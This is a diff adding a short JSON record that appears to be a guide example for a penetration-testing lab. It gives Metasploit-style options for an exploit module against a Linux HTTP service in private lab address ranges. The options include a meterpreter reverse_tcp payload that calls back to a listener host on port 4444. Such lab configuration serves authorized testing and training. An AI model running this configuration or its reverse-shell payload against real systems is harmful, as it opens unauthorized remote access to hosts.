@@ -1,0 +1,20 @@
+{
+  "record_id": "REF-003",
+  "title": "Rehber Örneği - Tutarlı Linux Laboratuvar Yapılandırması",
+  "source": "guide_example",
+  "module": "exploit/linux/http/sample_lab_service",
+  "target_os": "linux",
+  "target_arch": "x64",
+  "authorized_scope": ["10.10.0.0/16", "192.168.56.0/24"],
+  "options": {
+    "RHOSTS": "192.168.56.105",
+    "RPORT": "8443",
+    "SSL": "true",
+    "TARGETURI": "/admin/health",
+    "PAYLOAD": "linux/x64/meterpreter/reverse_tcp",
+    "LHOST": "192.168.56.1",
+    "LPORT": "4444",
+    "WORKSPACE": "lab_linux_2026",
+    "ConnectTimeout": "10"
+  }
+}
